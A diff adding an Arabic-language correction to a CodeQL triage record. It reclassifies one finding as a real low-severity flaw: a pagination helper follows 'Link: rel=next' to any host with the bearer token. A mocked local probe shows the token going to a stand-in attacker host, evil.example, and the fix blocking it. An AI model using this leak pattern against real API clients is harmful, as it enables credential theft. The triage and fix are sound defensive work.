@@ -58,6 +58,38 @@
 | [19](https://github.com/waslah-app/core/security/code-scanning/19) | `js/file-access-to-http` | `tools/doc-gate/doc-gate.mjs:378` | إيجابي كاذب | المضيفُ ثابت `api.github.com`؛ المسارُ من `GITHUB_REPOSITORY` ورقمِ الطلبِ من ملفِّ `GITHUB_EVENT_PATH` الذي يكتبه المشغّل (رقمٌ موجبٌ مُتحقَّق). طلبُ `GET` للقراءة فقط؛ لا يُرسَلُ محتوى ملف. مثل #8. | رفض `false positive` |
 | [20](https://github.com/waslah-app/core/security/code-scanning/20) | `js/file-access-to-http` | `tools/doc-gate/doc-gate.mjs:401` | إيجابي كاذب | مثل #19: `headArrival` يطلب `check-suites` للرأسِ من ملفِّ الحدث، والرأسُ يجب أن يُحلَّ في `git diff` أوّلاً (رفضٌ مغلق). `GET` فقط. | رفض `false positive` |
 
+## تصحيح 2027-01-02 — #18 و#19 (المحرك 1.1.1)
+
+- **#19 (`js/file-access-to-http`، `doc-gate.mjs:378`) — الحكم يتغيّر إلى «صحيح، منخفض».** حكم 2027-01-01 قال «المضيف ثابت `api.github.com`». هذا يصحّ للصفحة الأولى فقط: `fetchAllPages` يتبع رابط `Link: rel="next"` أيًّا كان مضيفه ويرسل إليه `Authorization: Bearer`. مسبار (FACT، محليًا): صفحة أولى تشير إلى `https://evil.example` فيُرسل الرمز إليه على 1.1.0. الخطورة منخفضة لأن الترويسة تأتي من GitHub عبر TLS، لكن الحكم المكتوب غير صحيح. الإصلاح: المحرك 1.1.1 يرفض أي أصل غير `https://api.github.com` قبل الطلب.
+- **#18 (`js/regex-injection`، `:236`) — الحكم «إيجابي كاذب» يبقى صحيحًا، والمصدر أُزيل.** 1.1.1 لا يبني `RegExp` من `--pr`؛ يستعمل `mentionsPrNumber` (بحث نصّي).
+- **#20 (`:401`):** المضيف ثابت فعلًا (`headArrival` يبني الرابط حرفيًا على `https://api.github.com`)، والحكم يبقى.
+- **ملاحظة:** `integrity.mjs` (`paged`، السطر 584) يتبع `Link: rel="next"` بالطريقة نفسها بلا فحص مضيف، ويتوقف صامتًا بعد 20 صفحة. حكم #9 يعتمد على الافتراض نفسه. أُصلح في المدقّق 1.3.1 (#226 للبصمات ثم #227 للبايتات)، وصُحّح حكمه في `CODEQL_TRIAGE_2027-01-02.md`.
+
+### مخرجات المسبار (FACT، محلي، Node v20.20.2، 2027-01-02)
+
+`fetchAllPages` يُستدعى بدالة `fetch` مزيّفة تسجّل كل طلب، فلا يغادر الجهاز أي طلب. الصفحة الأولى تعيد `Link: <https://evil.example/x?page=2>; rel="next"`. `dg110.mjs` هو `doc-gate.mjs` على `origin/main` (`9dc0744a799622cca45a070c5799216bb73f66fc`)، و`dg111.mjs` هو الملف على هذا الفرع.
+
+```
+$ node probe.mjs ./dg110.mjs   # sha256 bf4aa77b106d7bbb470be3e3058adfd48001fb696113a241dd73cce2b4df8819
+1.1.0 {"items":[]} [
+  'https://api.github.com/x?page=1 auth=Bearer SECRET',
+  'https://evil.example/x?page=2 auth=Bearer SECRET'
+]
+$ node probe.mjs ./dg111.mjs   # sha256 8f01f2c0384bcc49b9094933034fa1ee60d25a77199cfd7b99256a37566a2026
+1.1.1 {"error":"رابط خارج https://api.github.com — لا يُرسل الرمز"} [ 'https://api.github.com/x?page=1 auth=Bearer SECRET' ]
+```
+
+السكربت:
+
+```js
+const mod = await import(process.argv[2]);
+const calls = [];
+const impl = async (url, init) => { calls.push(`${url} auth=${init?.headers?.authorization}`); const first = calls.length === 1;
+  return { ok: true, status: 200, json: async () => [], headers: { get: (h) => (first && h.toLowerCase() === "link" ? '<https://evil.example/x?page=2>; rel="next"' : null) } }; };
+const r = await mod.fetchAllPages("https://api.github.com/x?page=1", "SECRET", impl);
+console.log(mod.ENGINE_VERSION, JSON.stringify(r), calls);
+```
+
 ## ما بقي
 
 - #2 يُغلق بدمج core#216. نسخ المحرك 1.1.0 إلى Market وMove Pro وTrust يغلق نظائره (market #49، move-pro #41،
